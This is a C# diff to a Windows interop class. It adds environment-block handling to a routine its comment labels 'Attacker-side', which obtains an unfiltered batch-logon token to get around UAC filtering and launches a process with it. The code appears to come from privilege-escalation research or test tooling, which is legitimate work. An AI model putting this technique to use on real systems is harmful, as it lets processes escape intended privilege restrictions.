@@ -483,6 +483,12 @@ internal static class Native
     private static extern bool LogonUserW(string lpszUsername, string? lpszDomain, string lpszPassword,
         int dwLogonType, int dwLogonProvider, out IntPtr phToken);
 
+    [DllImport("userenv.dll", SetLastError = true)]
+    private static extern bool CreateEnvironmentBlock(out IntPtr lpEnvironment, IntPtr hToken, bool bInherit);
+
+    [DllImport("userenv.dll", SetLastError = true)]
+    private static extern bool DestroyEnvironmentBlock(IntPtr lpEnvironment);
+
     /// <summary>
     /// Attacker-side: create an unfiltered LOGON32_LOGON_BATCH token for the
     /// attacker's own account (UAC only filters interactive logon types), then
@@ -495,6 +501,7 @@ internal static class Native
         pid = 0;
         detail = string.Empty;
         IntPtr token = IntPtr.Zero;
+        IntPtr env = IntPtr.Zero;
         try
         {
             bool assign = EnablePrivilege("SeAssignPrimaryTokenPrivilege");
@@ -504,13 +511,15 @@ internal static class Native
                 detail = $"LogonUser(LOGON32_LOGON_BATCH) err={Marshal.GetLastWin32Error()}";
                 return false;
             }
+            bool envOk = CreateEnvironmentBlock(out env, token, false);
+            uint flags = CREATE_NO_WINDOW | (env != IntPtr.Zero ? 0x00000400u : 0u);
             var si = new STARTUPINFO { cb = Marshal.SizeOf<STARTUPINFO>() };
             string cmd = "\"" + exe + "\" " + args;
             bool ok = CreateProcessAsUserW(token, exe, cmd, IntPtr.Zero, IntPtr.Zero, false,
-                CREATE_NO_WINDOW, IntPtr.Zero, null, ref si, out PROCESS_INFORMATION pi);
+                flags, env, null, ref si, out PROCESS_INFORMATION pi);
             if (!ok)
             {
-                detail = $"CreateProcessAsUserW err={Marshal.GetLastWin32Error()} assignEnabled={assign} quotaEnabled={quota}";
+                detail = $"CreateProcessAsUserW err={Marshal.GetLastWin32Error()} assignEnabled={assign} quotaEnabled={quota} envOk={envOk}";
                 return false;
             }
             pid = pi.dwProcessId;
@@ -518,7 +527,7 @@ internal static class Native
             uint wait = WaitForSingleObject(pi.hProcess, (uint)waitMs);
             GetExitCodeProcess(pi.hProcess, out uint exitCode);
             CloseHandle(pi.hProcess);
-            detail = $"LogonUser(LOGON32_LOGON_BATCH) ok assignEnabled={assign} quotaEnabled={quota} childPid={pid} wait={wait} childExit={exitCode}";
+            detail = $"LogonUser(LOGON32_LOGON_BATCH) ok assignEnabled={assign} quotaEnabled={quota} envOk={envOk} childPid={pid} wait={wait} childExit={exitCode}";
             return true;
         }
         catch (Exception ex)
@@ -528,6 +537,7 @@ internal static class Native
         }
         finally
         {
+            if (env != IntPtr.Zero) DestroyEnvironmentBlock(env);
             if (token != IntPtr.Zero) CloseHandle(token);
         }
     }
